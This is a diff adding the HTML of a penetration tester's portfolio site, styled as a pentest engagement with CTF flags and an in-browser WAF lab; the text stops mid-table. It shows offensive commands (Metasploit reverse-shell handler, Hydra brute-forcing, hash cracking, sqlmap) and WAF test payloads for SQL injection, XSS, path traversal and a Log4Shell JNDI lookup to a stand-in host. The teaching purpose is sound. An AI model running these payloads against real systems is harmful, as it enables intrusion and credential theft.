@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+<!--
+
+     ███   █   █   ████  █   █
+    █   █  ██  █  █      █   █
+    █████  █ █ █   ███   █████
+    █   █  █  ██      █  █   █
+    █   █  █   █  ████   █   █
+
+    You opened the source. Good instinct.
+
+    No frameworks. No trackers. No build step.
+    Plain HTML, CSS and JavaScript you can read top to bottom.
+
+    There are 5 flags on this site. Format: ansh{...}
+    Submit them in the shell: press ` (backtick) anywhere on the page.
+
+    dev note, remove before prod:
+    YW5zaHt2MTN3X3MwdXJjM18xc19yM2Mwbn0=
+
+-->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data:; connect-src 'self'; font-src 'self'; object-src 'none'; base-uri 'none'; form-action 'none'">
+  <title>Ansh Gautam · Penetration Tester (VAPT) · Mumbai</title>
+  <meta name="description" content="Ansh Gautam, penetration tester in Mumbai. Web application, network, Linux and Windows privilege escalation and Android app pentesting. M.Sc. Cybersecurity student, TryHackMe top 6%, published research on preventing WAF bypass. Open to VAPT and pentest roles.">
+  <meta name="author" content="Ansh Gautam">
+  <meta name="keywords" content="Ansh Gautam, penetration tester, VAPT, offensive security, Mumbai, web application security, OWASP Top 10, privilege escalation, Android pentesting, CAAPT, WAF bypass, red team">
+  <meta name="theme-color" content="#060708">
+  <meta name="color-scheme" content="dark">
+  <meta name="robots" content="index, follow, max-image-preview:large">
+  <link rel="canonical" href="https://ansh-gautam-1337.github.io/">
+
+  <meta property="og:type" content="profile">
+  <meta property="og:site_name" content="Ansh Gautam">
+  <meta property="og:title" content="Ansh Gautam · Penetration Tester">
+  <meta property="og:description" content="This portfolio is built like a pentest. Five flags are hidden in it. Recon, exploit, escalate: how many can you find?">
+  <meta property="og:url" content="https://ansh-gautam-1337.github.io/">
+  <meta property="og:image" content="https://ansh-gautam-1337.github.io/assets/img/og.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="Ansh Gautam, Penetration Tester. Five flags are hidden on this site.">
+  <meta property="profile:first_name" content="Ansh">
+  <meta property="profile:last_name" content="Gautam">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Ansh Gautam · Penetration Tester">
+  <meta name="twitter:description" content="This portfolio is built like a pentest. Five flags are hidden in it.">
+  <meta name="twitter:image" content="https://ansh-gautam-1337.github.io/assets/img/og.png">
+
+  <link rel="icon" href="assets/img/favicon.svg" type="image/svg+xml">
+  <link rel="apple-touch-icon" href="assets/img/apple-touch-icon.png">
+  <link rel="author" href="humans.txt">
+  <link rel="stylesheet" href="assets/css/style.css">
+
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@type": "Person",
+    "@id": "https://ansh-gautam-1337.github.io/#person",
+    "name": "Ansh Gautam",
+    "jobTitle": "Penetration Tester",
+    "description": "Penetration tester (VAPT) in Mumbai and M.Sc. Cybersecurity student at the University of Mumbai. TryHackMe top 6% globally. Published research on preventing Web Application Firewall bypass.",
+    "url": "https://ansh-gautam-1337.github.io/",
+    "image": "https://ansh-gautam-1337.github.io/assets/img/og.png",
+    "address": { "@type": "PostalAddress", "addressLocality": "Mumbai", "addressCountry": "IN" },
+    "worksFor": { "@type": "EducationalOrganization", "name": "MVM Education Campus" },
+    "affiliation": { "@type": "CollegeOrUniversity", "name": "University of Mumbai" },
+    "alumniOf": { "@type": "CollegeOrUniversity", "name": "S.E.S. Raheja College of Arts & Commerce" },
+    "hasCredential": {
+      "@type": "EducationalOccupationalCredential",
+      "name": "CAAPT: Certified Android Application Penetration Tester",
+      "recognizedBy": { "@type": "Organization", "name": "Redfox Cybersecurity Academy" }
+    },
+    "knowsAbout": ["Penetration Testing", "Vulnerability Assessment and Penetration Testing", "Web Application Security", "OWASP Top 10", "Privilege Escalation", "Android Application Security", "Web Application Firewalls", "Active Directory", "Social Engineering", "Prompt Injection", "Burp Suite", "Metasploit", "Nmap"],
+    "sameAs": [
+      "https://www.linkedin.com/in/ansh-gautam10110/",
+      "https://github.com/Ansh-Gautam-1337",
+      "https://tryhackme.com/p/AnshGautam"
+    ]
+  }
+  </script>
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@type": "ScholarlyArticle",
+    "headline": "Advanced Techniques for Preventing the Bypass of Web Application Firewalls",
+    "author": { "@id": "https://ansh-gautam-1337.github.io/#person", "name": "Ansh Gautam" },
+    "datePublished": "2025-12",
+    "isPartOf": { "@type": "Periodical", "name": "International Journal of Advanced Multidisciplinary Research and Educational Development (IJAMRED)", "issn": "3107-6513" },
+    "url": "https://www.ijamred.com/volume1/issue4/IJAMRED-V1I4P32.pdf"
+  }
+  </script>
+
+  <script defer src="assets/js/core.js"></script>
+  <script defer src="assets/js/scene-gl.js"></script>
+  <script defer src="assets/js/scene.js"></script>
+  <script defer src="assets/js/lab.js"></script>
+  <script defer src="assets/js/terminal.js"></script>
+  <script defer src="assets/js/fx.js"></script>
+  <script defer src="assets/js/main.js"></script>
+</head>
+<body>
+  <a class="skip" href="#main">Skip to content</a>
+
+  <canvas id="scene" aria-hidden="true"></canvas>
+  <canvas id="scene-labels" aria-hidden="true"></canvas>
+  <div class="grain" aria-hidden="true"></div>
+  <div class="scanlines" aria-hidden="true"></div>
+  <div class="frame" aria-hidden="true"><i></i><i></i><i></i><i></i></div>
+  <div class="reticle" id="reticle" aria-hidden="true"><i class="r-c tl"></i><i class="r-c tr"></i><i class="r-c bl"></i><i class="r-c br"></i><i class="r-dot"></i><span class="r-label" id="reticle-label"></span></div>
+  <div class="progress" aria-hidden="true"><span id="progress-bar"></span></div>
+
+  <div id="boot" class="boot" aria-hidden="true">
+    <pre id="boot-log"></pre>
+    <p class="boot-skip">press any key</p>
+  </div>
+
+  <div id="admin-banner" class="admin-banner" hidden>
+    <span class="tag">role=admin</span>
+    <span>Access granted. You edited a cookie and the server believed you. Here's why that's a bug:</span>
+    <code id="admin-flag"></code>
+  </div>
+
+  <header class="nav" id="nav">
+    <a class="brand" href="#top" aria-label="Ansh Gautam, back to top">
+      <span class="brand-mark" aria-hidden="true">&gt;_</span>
+      <span class="brand-name">ansh<span class="at">@</span>gautam</span>
+    </a>
+    <nav class="nav-links" aria-label="Sections">
+      <a href="#recon" data-nav="1"><span>01</span>recon</a>
+      <a href="#enum" data-nav="2"><span>02</span>enum</a>
+      <a href="#exploit" data-nav="3"><span>03</span>exploit</a>
+      <a href="#privesc" data-nav="4"><span>04</span>privesc</a>
+      <a href="#persist" data-nav="5"><span>05</span>persist</a>
+      <a href="#exfil" data-nav="6"><span>06</span>exfil</a>
+    </nav>
+    <div class="nav-actions">
+      <a class="btn-ghost nav-resume" href="assets/Ansh_Gautam_Resume.pdf" target="_blank" rel="noopener">resume<b>.pdf</b></a>
+      <button class="btn-ghost" id="tldr-open" type="button">recruiter? <b>tl;dr</b></button>
+      <button class="btn-shell" id="shell-open" type="button" aria-label="Open terminal"><span aria-hidden="true">&gt;_</span><span class="lbl">shell</span><kbd>`</kbd></button>
+    </div>
+  </header>
+
+  <main id="main">
+
+    <!-- ================================================================ HERO -->
+    <section class="hero" id="top" data-phase="0">
+      <div class="scene-drag" id="scene-drag" aria-hidden="true"><span class="drag-hint"><b>drag</b> to orbit · <b>click</b> to ping</span></div>
+      <div class="hero-log" aria-hidden="true"><p class="hl-head"><span class="ps">$</span> tail -f /var/log/engagement.log</p><div class="hl-lines" id="hero-log"></div></div>
+      <div class="wrap hero-inner">
+        <p class="eyebrow"><span class="pulse" aria-hidden="true"></span><span>engagement in progress · scope: <b>ansh.gautam</b></span></p>
+        <h1 class="hero-name" aria-label="Ansh Gautam">
+          <span class="line" data-scramble aria-hidden="true">ANSH</span>
+          <span class="line" data-scramble aria-hidden="true">GAUTAM</span>
+        </h1>
+        <p class="hero-role">Penetration Tester <i>/</i> VAPT <i>/</i> Offensive Security</p>
+        <p class="hero-lead">I break into web apps, Linux boxes and Windows domains, then write the report that gets them fixed. This site is built like an engagement. Scroll to run it.</p>
+        <div class="hero-cta">
+          <a class="btn btn-primary" href="#recon">Begin recon <span aria-hidden="true">↓</span></a>
+          <button class="btn" id="hero-shell" type="button">Open a shell <kbd>`</kbd></button>
+        </div>
+      </div>
+      <div class="hud wrap" aria-label="Status">
+        <div><span>loc</span>19.0760°N 72.8777°E</div>
+        <div><span>ist</span><time id="clock">--:--:--</time></div>
+        <div><span>inbound</span><b id="inbound">direct</b></div>
+        <div><span>status</span><b class="ok">open to work</b></div>
+        <div><span>flags</span><b id="hud-flags">0/5</b></div>
+      </div>
+    </section>
+
+    <!-- ================================================================ 01 RECON -->
+    <section class="sec" id="recon" data-phase="1">
+      <div class="wrap">
+        <header class="sec-head">
+          <p class="sec-tag"><b>01</b><span>recon</span><code>$ whoami</code></p>
+          <h2 data-scramble>Know your target.</h2>
+        </header>
+
+        <div class="recon-grid">
+          <div class="prose">
+            <p class="big">I'm a <mark class="redact">penetration tester</mark> from Mumbai and an <mark class="redact">M.Sc. Cybersecurity student</mark> at the University of Mumbai. I work the offensive side: web applications, Linux and Windows privilege escalation, Android apps, and the human layer that phishing goes after.</p>
+            <p>I also teach it. As an <mark class="redact">Assistant Professor</mark> I run hands-on labs on Kali, DVWA and Wireshark for classes of 40 to 50 students, and before that I trained <mark class="redact">three batches of ethical hackers</mark> on the full attack lifecycle. Explaining an exploit to a room is the fastest way to find out whether you really understand it.</p>
+            <p>My M.Sc. research covers the defensive half of the same problem: how attackers slip payloads past Web Application Firewalls, and how to stop them. It's published, and there's a working version of the idea <a href="#lab">further down this page</a>.</p>
+          </div>
+
+          <dl class="whois panel corners">
+            <div class="whois-head"><span>whois ansh.gautam</span><span class="dot ok"></span></div>
+            <div><dt>name</dt><dd>Ansh Gautam</dd></div>
+            <div><dt>role</dt><dd>Penetration Tester · VAPT</dd></div>
+            <div><dt>now</dt><dd>Assistant Professor, Cybersecurity &amp; IT</dd></div>
+            <div><dt>based</dt><dd>Mumbai, IN · open to remote</dd></div>
+            <div><dt>studying</dt><dd>M.Sc. Cybersecurity, University of Mumbai · CGPA 8.50</dd></div>
+            <div><dt>cert</dt><dd>CAAPT · Android App Pentester</dd></div>
+            <div><dt>research</dt><dd>Preventing WAF bypass · IJAMRED 2025</dd></div>
+            <div><dt>seeking</dt><dd class="ok">Penetration Tester / VAPT role</dd></div>
+          </dl>
+        </div>
+
+        <ul class="stats" aria-label="Numbers">
+          <li><b data-count="6" data-prefix="top " data-suffix="%">top 6%</b><span>TryHackMe, global</span></li>
+          <li><b data-count="67">67</b><span>hands-on labs rooted</span></li>
+          <li><b data-count="8280" data-sep>8,280</b><span>TryHackMe points</span></li>
+          <li><b data-count="3">3</b><span>batches of hackers trained</span></li>
+        </ul>
+
+        <div class="fp panel corners" id="fingerprint">
+          <div class="fp-head">
+            <p><span class="dim">recon works both ways.</span> Here's what this page learned about you in the time it took to load.</p>
+            <code>$ ./fingerprint --target you</code>
+          </div>
+          <dl class="fp-list" id="fp-list"></dl>
+          <p class="fp-note">Read by JavaScript inside your own browser. Nothing was stored or sent anywhere; open the network tab and check. This is the minimum any website can see, and ad networks combine dozens more signals than this.</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================================================================ 02 ENUM -->
+    <section class="sec" id="enum" data-phase="2">
+      <div class="wrap">
+        <header class="sec-head">
+          <p class="sec-tag"><b>02</b><span>enumeration</span><code>$ nmap -sV -p- ansh.gautam</code></p>
+          <h2 data-scramble>Open ports.</h2>
+          <p class="sec-lead">My skills, the way a scanner would report them. Every port number means something, if you know where to look.</p>
+        </header>
+
+        <div class="term-win panel">
+          <div class="term-bar"><i></i><i></i><i></i><span>zsh: nmap</span></div>
+          <div class="nmap" id="nmap">
+            <p class="nm-pre">Starting Nmap 7.95 ( https://nmap.org ) at <span id="nmap-date">2026-12-06 14:02</span> IST</p>
+            <p class="nm-pre">Nmap scan report for ansh.gautam (127.0.0.1)<br>Host is up (0.00042s latency).<br>Not shown: 65522 closed tcp ports (reset)</p>
+            <table>
+              <thead><tr><th>PORT</th><th>STATE</th><th>SERVICE</th><th>VERSION</th></tr></thead>
+              <tbody>
+                <tr class="closed"><td>21/tcp</td><td>closed</td><td>ftp</td><td>anonymous login disabled. nice try.</td></tr>
+                <tr><td>22/tcp</td><td>open</td><td>ssh</td><td>Linux privesc · RHEL administration · SSH hardening · CIS Benchmarks</td></tr>
+                <tr><td>53/udp</td><td>open</td><td>domain</td><td>Reconnaissance &amp; enumeration · network penetration testing</td></tr>
+                <tr><td>80/tcp</td><td>open</td><td>http</td><td>Web app pentesting · OWASP Top 10 · SQLi, XSS, command injection, file upload</td></tr>
+                <tr><td>443/tcp</td><td>open</td><td>https</td><td>WAF research · SafeLine · custom WAF prototype · VAPT reporting</td></tr>
+                <tr><td>445/tcp</td><td>open</td><td>microsoft-ds</td><td>Windows privesc · Active Directory administration · Windows Server</td></tr>
+                <tr><td>1337/tcp</td><td>open</td><td>waste</td><td>Python · Bash · PHP · tooling and automation</td></tr>
+                <tr><td>1812/udp</td><td>open</td><td>radius</td><td>Wi-Fi security testing · OpenWrt</td></tr>
+                <tr><td>3306/tcp</td><td>open</td><td>mysql</td><td>SQL injection · PHP/MySQL · WordPress</td></tr>
+                <tr><td>4444/tcp</td><td>open</td><td>krb524?</td><td>Metasploit · exploitation · password attacks (Hydra, John, Hashcat)</td></tr>
+                <tr><td>5555/tcp</td><td>open</td><td>adb</td><td>Android application pentesting · CAAPT certified</td></tr>
+                <tr><td>8080/tcp</td><td>open</td><td>http-proxy</td><td>Burp Suite · Proxy, Repeater, Intruder</td></tr>
+                <tr><td>11434/tcp</td><td>open</td><td>unknown</td><td>Prompt injection · testing AI applications</td></tr>
+                <tr class="filtered"><td>31337/tcp</td><td>filtered</td><td>Elite</td><td>Phishing &amp; social engineering · authorised demos only</td></tr>
+              </tbody>
+            </table>
+            <p class="nm-post">Service Info: Host: gautam; OSs: Linux, Windows, Android; CPE: cpe:/o:linux:linux_kernel</p>
+            <p class="nm-post">Nmap done: 1 IP address (1 host up) scanned in 13.37 seconds</p>
+          </div>
+        </div>
+
+        <div class="arsenal">
+          <h3 class="mini">arsenal <span class="dim">· hover or tap a tool for how I actually run it</span></h3>
+          <div class="tools" id="tools">
+            <button type="button" data-cmd="nmap -sC -sV -p- --min-rate 5000 -oA scans/full $IP">Nmap</button>
+            <button type="button" data-cmd="msfconsole -q -x 'use exploit/multi/handler; set payload linux/x64/shell_reverse_tcp; set LHOST tun0; run'">Metasploit</button>
+            <button type="button" data-cmd="Proxy on 127.0.0.1:8080 → Repeater for manual tampering → Intruder for the boring parts">Burp Suite</button>
+            <button type="button" data-cmd="sqlmap -r req.txt --batch --level 5 --risk 3 --dbs">sqlmap</button>
+            <button type="button" data-cmd="ffuf -u http://$IP/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt -fc 404">ffuf</button>
+            <button type="button" data-cmd="gobuster dir -u http://$IP -w /usr/share/wordlists/dirb/common.txt -x php,txt,bak">Gobuster</button>
+            <button type="button" data-cmd="hydra -l admin -P rockyou.txt $IP http-post-form '/login:user=^USER^&amp;pass=^PASS^:F=incorrect'">Hydra</button>
+            <button type="button" data-cmd="hashcat -m 1000 -a 0 ntlm.txt rockyou.txt -r rules/best64.rule">Hashcat</button>
+            <button type="button" data-cmd="john --wordlist=rockyou.txt --format=raw-md5 hashes.txt">John</button>
+            <button type="button" data-cmd="nikto -h http://$IP -Tuning 123b">Nikto</button>
+            <button type="button" data-cmd="Advanced Scan → credentialed → CIS compliance audit → export findings">Nessus</button>
+            <button type="button" data-cmd="tcp.flags.syn == 1 &amp;&amp; tcp.flags.ack == 0">Wireshark</button>
+            <button type="button" data-cmd="sudo apt update &amp;&amp; sudo apt full-upgrade -y">Kali Linux</button>
+            <button type="button" data-cmd="docker compose up -d   # SafeLine WAF, Nextcloud, 3CX behind Portainer">Docker</button>
+            <button type="button" data-cmd="Security Level: low → medium → high → impossible. Then read the source to see why.">DVWA</button>
+          </div>
+          <p class="readout" id="readout" aria-live="polite"><span class="ps">$</span> <span id="readout-cmd">select a tool</span></p>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================================================================ 03 EXPLOIT -->
+    <section class="sec" id="exploit" data-phase="3">
+      <div class="wrap">
+        <header class="sec-head">
+          <p class="sec-tag"><b>03</b><span>exploitation</span><code>msf6 &gt; show modules</code></p>
+          <h2 data-scramble>Modules loaded.</h2>
+          <p class="sec-lead">Tools I've written, and boxes I've written up. Half of them break things. The other half stop it.</p>
+        </header>
+
+        <div class="modules">
+          <article class="mod tilt">
+            <p class="mod-path">auxiliary/defense/waf_prototype</p>
+            <h3>Web Application Firewall</h3>
+            <p>M.Sc. project. Inspects HTTP requests for SQL injection and XSS payloads and rate-limits abusive clients. The research behind it is published.</p>
+            <ul class="tags"><li>Python</li><li>HTTP</li><li>SQLi</li><li>XSS</li><li>rate limiting</li></ul>
+            <p class="mod-meta"><span>Rank: <b class="ok">excellent</b></span><a href="#lab" class="go">attack it below →</a></p>
+          </article>
+          <article class="mod tilt">
+            <p class="mod-path">auxiliary/scanner/linux/hardening_audit</p>
+            <h3>Linux Hardening Audit Tool</h3>
+            <p>CLI that audits a Linux host against CIS Benchmarks: firewall state, SSH configuration, file permissions and password policy.</p>
+            <ul class="tags"><li>Python</li><li>CIS</li><li>SSH</li><li>UFW / firewalld</li></ul>
+            <p class="mod-meta"><span>Rank: <b class="ok">excellent</b></span><a href="https://github.com/Ansh-Gautam-1337" target="_blank" rel="noopener" class="go">source →</a></p>
+          </article>
+          <article class="mod tilt">
+            <p class="mod-path">auxiliary/analyze/password_wordlist</p>
+            <h3>Password Analyzer &amp; Wordlist Generator</h3>
+            <p>Scores password strength by entropy and builds targeted wordlists for password-cracking assessments.</p>
+            <ul class="tags"><li>Python</li><li>entropy</li><li>wordlists</li></ul>
+            <p class="mod-meta"><span>Rank: <b>great</b></span><a href="#lab" class="go" data-lab="pw">try it below →</a></p>
+          </article>
+          <article class="mod tilt">
+            <p class="mod-path">post/crypto/aes256_vault</p>
+            <h3>Secure File Storage</h3>
+            <p>Cross-platform encrypted file vault. AES-256 encryption, PBKDF2 key derivation, SHA-256 integrity checks.</p>
+            <ul class="tags"><li>Python</li><li>PyQt5</li><li>AES-256</li><li>PBKDF2</li></ul>
+            <p class="mod-meta"><span>Rank: <b>great</b></span><a href="https://github.com/Ansh-Gautam-1337" target="_blank" rel="noopener" class="go">source →</a></p>
+          </article>
+          <article class="mod tilt wide">
+            <p class="mod-path">writeups/linux/backupcorp</p>
+            <h3>BackupCorp: user to root</h3>
+            <p>Full writeup of a Linux box, start to finish.</p>
+            <ol class="chain" aria-label="Attack chain">
+              <li><span>01</span>command injection</li>
+              <li><span>02</span>hardcoded credentials</li>
+              <li><span>03</span>sudo abuse</li>
+              <li class="root"><span>#</span>root</li>
+            </ol>
+            <p class="mod-meta"><span>Also: Advent of Cyber 2024 &amp; 2025, full 2025 solution set published</span><a href="https://github.com/Ansh-Gautam-1337/Backupcorp-Writeup" target="_blank" rel="noopener" class="go">read on GitHub →</a></p>
+          </article>
+        </div>
+
+        <!-- LAB -->
+        <div class="lab panel corners" id="lab">
+          <div class="lab-head">
+            <div>
+              <h3>Don't take my word for it. Attack it.</h3>
+              <p class="dim">Three small labs, running entirely in your browser.</p>
+            </div>
+            <div class="lab-tabs" role="tablist" aria-label="Labs">
+              <button role="tab" id="tab-waf" aria-controls="pane-waf" aria-selected="true" data-tab="waf">waf.py</button>
+              <button role="tab" id="tab-pw" aria-controls="pane-pw" aria-selected="false" data-tab="pw" tabindex="-1">entropy.py</button>
+              <button role="tab" id="tab-idn" aria-controls="pane-idn" aria-selected="false" data-tab="idn" tabindex="-1">homograph.html</button>
+            </div>
+          </div>
+
+          <!-- WAF -->
+          <div class="lab-pane" id="pane-waf" role="tabpanel" aria-labelledby="tab-waf">
+            <p class="lab-intro">A client-side model of my WAF's detection logic. Most bypasses work because the firewall and the backend read the same request differently. <b>Naive</b> mode pattern-matches the raw input. <b>Hardened</b> mode normalises it first, the way the backend will, and then matches. Try to get a payload through.</p>
+            <div class="waf-controls">
+              <div class="seg" role="group" aria-label="WAF mode">
+                <button type="button" data-mode="naive" aria-pressed="false">naive</button>
+                <button type="button" data-mode="hardened" aria-pressed="true">hardened</button>
+              </div>
+              <span class="dim small" id="waf-rate">0 / 8 requests · 10s window</span>
+            </div>
+            <div class="waf-input">
+              <label for="waf-in">GET /search?q=</label>
+              <input id="waf-in" type="text" spellcheck="false" autocomplete="off" autocapitalize="off" placeholder="' OR 1=1-- -">
+              <button type="button" class="btn btn-primary small" id="waf-send">send</button>
+            </div>
+            <div class="presets" id="waf-presets" aria-label="Example payloads">
+              <button type="button">' OR 1=1-- -</button>
+              <button type="button">%27%20OR%201%3D1--%20-</button>
+              <button type="button">1 UNION/**/SELECT username,password FROM users</button>
+              <button type="button">&lt;svg/onload=alert(1)&gt;</button>
+              <button type="button">&amp;#x3C;script&amp;#x3E;alert(1)&amp;#x3C;/script&amp;#x3E;</button>
+              <button type="button">＜script＞alert(1)＜/script＞</button>
+              <button type="button">..%252f..%252f..%252fetc%252fpasswd</button>
+              <button type="button">${jndi:ldap://x.x/a}</button>
+              <button type="button">hello world</button>
+            </div>
+            <div class="waf-out" id="waf-out" aria-live="polite"></div>
+            <p class="lab-foot">Got something past hardened mode? That's a finding, and I'd like to hear about it. <a href="#" id="waf-report">Report it to me →</a></p>
+          </div>
+
+          <!-- PASSWORD -->
+          <div class="lab-pane" id="pane-pw" role="tabpanel" aria-labelledby="tab-pw" hidden>
+            <p class="lab-intro">How long would your password survive a real attack? Real crackers don't brute-force blindly; they try wordlists, names, years and keyboard walks first. This scores the way they attack. <b>Runs locally. Use a fake one anyway.</b></p>
+            <div class="pw-input">
+              <label for="pw-in">password</label>
+              <input id="pw-in" type="password" spellcheck="false" autocomplete="off" autocapitalize="off" placeholder="try: Mumbai@2001">
+              <button type="button" class="btn small" id="pw-toggle" aria-pressed="false">show</button>
+            </div>
+            <div class="pw-out" id="pw-out" aria-live="polite"></div>
+            <p class="lab-foot small dim">Rates from public hashcat benchmarks on a single RTX 4090: NTLM ≈ 288 GH/s, MD5 ≈ 164 GH/s, bcrypt (cost 10) ≈ 5.7 kH/s. Times are worst case for you: full keyspace, half searched on average.</p>
+          </div>
+
+          <!-- HOMOGRAPH -->
+          <div class="lab-pane" id="pane-idn" role="tabpanel" aria-labelledby="tab-idn" hidden>
+            <p class="lab-intro">From my "Think Like a Hacker" session. One of these is the real domain. Which one would you click?</p>
+            <div class="idn-pick" id="idn-pick">
+              <button type="button" data-d="apple.com">apple.com</button>
+              <button type="button" data-d="аррӏе.com">аррӏе.com</button>
+            </div>
+            <div class="idn-check">
+              <label for="idn-in">check any domain</label>
+              <input id="idn-in" type="text" spellcheck="false" autocomplete="off" autocapitalize="off" placeholder="раypal.com">
+            </div>
+            <div class="idn-out" id="idn-out" aria-live="polite"></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ================================================================ 04 PRIVESC -->
+    <section class="sec" id="privesc" data-phase="4">
+      <div class="wrap">
+        <header class="sec-head">
+          <p class="sec-tag"><b>04</b><span>privilege escalation</span><code>$ sudo -l</code></p>
+          <h2 data-scramble>Every role, one level up.</h2>
+          <p class="sec-lead">Career history, read as an escalation path.</p>
+        </header>
+
+        <ol class="ladder">
+          <li class="rung">
+            <p class="uid">uid=1000(<b>student</b>) gid=1000(bsc-it)</p>
+            <div class="rung-body">
+              <h3>B.Sc. Information Technology</h3>
+              <p class="org">S.E.S. Raheja College of Arts &amp; Commerce <span>Jul 2021 – Feb 2024</span></p>
+              <p>Graduated with a CGPA of 8.70/10.</p>
+            </div>
+          </li>
+          <li class="rung">
+            <p class="uid">uid=1001(<b>researcher and student</b>) gid=1001(msc-cyber)</p>
+            <div class="rung-body">
+              <h3>M.Sc. Cybersecurity</h3>
+              <p class="org">Department of IT, University of Mumbai <span>Jun 2024 – present</span></p>
+              <p>Currently enrolled, CGPA 8.50/10. Built a prototype WAF as the M.Sc. project and published the research on preventing WAF bypass.</p>
+            </div>
+          </li>
+          <li class="rung">
+            <p class="uid">uid=1002(<b>freelancer</b>) gid=1002(web)</p>
+            <div class="rung-body">
+              <h3>Freelance Web Developer</h3>
+              <p class="org">Self-employed <span>Jun 2025 – Nov 2026</span></p>
+              <ul>
+                <li>Built a WordPress admissions portal for a study-abroad consultancy, with appointment booking and chatbot integration.</li>
+                <li>Built a custom appointment-booking site for a unisex salon and ran its Google and Meta Ads campaigns.</li>
+              </ul>
+            </div>
+          </li>
+          <li class="rung">
+            <p class="uid">uid=1003(<b>instructor</b>) gid=1003(redteam)</p>
+            <div class="rung-body">
+              <h3>Ethical Hacking Instructor</h3>
+              <p class="org">Weblink Computer Institute, Mumbai <span>Jul 2025 – May 2026</span></p>
+              <ul>
+                <li>Trained three batches on the full attack lifecycle: reconnaissance, exploitation, privilege escalation, phishing, Wi-Fi security testing, and prompt injection against AI applications.</li>
+              </ul>
+            </div>
+          </li>
+          <li class="rung current">
+            <p class="uid">uid=1004(<b>professor</b>) gid=1004(faculty) groups=redteam,blueteam,msc-student</p>
+            <div class="rung-body">
+              <h3>Assistant Professor, Cybersecurity &amp; IT</h3>
+              <p class="org">MVM Education Campus, Mumbai <span>Jun 2026 – present</span></p>
+              <ul>
+                <li>Teach cybersecurity practicals, RHEL server administration, computer networks, cloud virtualisation (VMware ESXi, Xen Server), PHP/MySQL and Python to classes of 40 to 50.</li>
+                <li>Run labs on Kali Linux, DVWA and Wireshark: web exploitation, traffic analysis, SSH and firewall configuration with UFW and firewalld.</li>
+                <li>Designed and delivered "Think Like a Hacker": live HTML-crafted phishing emails, camera phishing, homograph domains and a USB Rubber Ducky keystroke-injection attack.</li>
+              </ul>
+            </div>
+          </li>
+          <li class="rung next">
+            <p class="uid">uid=0(<b>root</b>) gid=0(your-team)</p>
+            <div class="rung-body">
+              <h3>Penetration Tester at your company</h3>
+              <p>The last escalation isn't one I can exploit. It has to be granted.</p>
+              <a class="btn btn-primary" href="#exfil">Grant access →</a>
+            </div>
+          </li>
+        </ol>
+      </div>
+    </section>
+
+    <!-- ================================================================ 05 PERSIST -->
+    <section class="sec" id="persist" data-phase="5">
+      <div class="wrap">
+        <header class="sec-head">
+          <p class="sec-tag"><b>05</b><span>persistence</span><code>$ crontab -l</code></p>
+          <h2 data-scramble>What keeps running.</h2>
+          <p class="sec-lead">Research, certifications, community, and the lab that never gets switched off.</p>
+        </header>
+
+        <div class="persist-grid">
+          <article class="paper panel corners tilt">
+            <p class="kicker">publication · Nov–Dec 2025</p>
+            <h3>Advanced Techniques for Preventing the Bypass of Web Application Firewalls</h3>
+            <p class="dim">International Journal of Advanced Multidisciplinary Research and Educational Development (IJAMRED), Vol. 1, Issue 4. ISSN 3107-6513.</p>
+            <a class="btn" href="https://www.ijamred.com/volume1/issue4/IJAMRED-V1I4P32.pdf" target="_blank" rel="noopener">Read the paper →</a>
+          </article>
+
+          <article class="talk panel corners tilt">
+            <p class="kicker">talk · Jul 2026</p>
+            <h3>Think Like a Hacker</h3>
+            <p class="dim">Security awareness session at MVM Education Campus, built around live attacks:</p>
+            <ul class="ticks">
+              <li>HTML-crafted phishing emails impersonating real companies</li>
+              <li>Camera phishing</li>
+              <li>Homograph domains (<a href="#lab" data-lab="idn">try it</a>)</li>
+              <li>USB Rubber Ducky keystroke injection</li>
+            </ul>
+          </article>
+
+          <article class="thm panel corners">
+            <p class="kicker">tryhackme.com/p/AnshGautam</p>
+            <div class="thm-big"><b>Top 6%</b><span>globally</span></div>
+            <dl class="thm-stats">
+              <div><dt>rank</dt><dd>150,611</dd></div>
+              <div><dt>rooms</dt><dd>67</dd></div>
+              <div><dt>points</dt><dd>8,280</dd></div>
+            </dl>
+            <p class="dim small">Linux &amp; Windows boxes owned end to end: Agent Sudo, Linux PrivEsc, Windows PrivEsc and more. OWASP Top 10 drilled on DVWA.</p>
+            <a class="go" href="https://tryhackme.com/p/AnshGautam" target="_blank" rel="noopener">profile →</a>
+          </article>
+
+          <article class="certs panel corners">
+            <p class="kicker">certifications &amp; training</p>
+            <ul class="cert-list">
+              <li><b>CAAPT</b> Certified Android Application Penetration Tester<span>Redfox Cybersecurity Academy · 2025</span></li>
+              <li><b>Pentest</b> Introduction to Penetration Testing<span>Centri · 2026</span></li>
+              <li><b>Cisco</b> Introduction to Cybersecurity<span>Cisco Networking Academy · 2025</span></li>
+              <li><b>AoC</b> Advent of Cyber 2024 &amp; 2025<span>TryHackMe</span></li>
+              <li><b>Forage</b> Cybersecurity job simulations<span>Deloitte Australia (2026), Mastercard, Telstra (2025)</span></li>
+            </ul>
+          </article>
+
+          <article class="homelab term-win panel wide">
+            <div class="term-bar"><i></i><i></i><i></i><span>homelab: docker ps</span></div>
+            <div class="dps">
+              <table>
+                <thead><tr><th>CONTAINER</th><th>IMAGE</th><th>STATUS</th><th>ROLE</th></tr></thead>
+                <tbody>
+                  <tr><td>waf</td><td>safeline</td><td class="ok">Up</td><td>Web Application Firewall in front of everything</td></tr>
+                  <tr><td>nas</td><td>nextcloud</td><td class="ok">Up</td><td>Self-hosted NAS</td></tr>
+                  <tr><td>voip</td><td>3cx</td><td class="ok">Up</td><td>VoIP phone system</td></tr>
+                  <tr><td>mgmt</td><td>portainer</td><td class="ok">Up</td><td>Container management</td></tr>
+                </tbody>
+              </table>
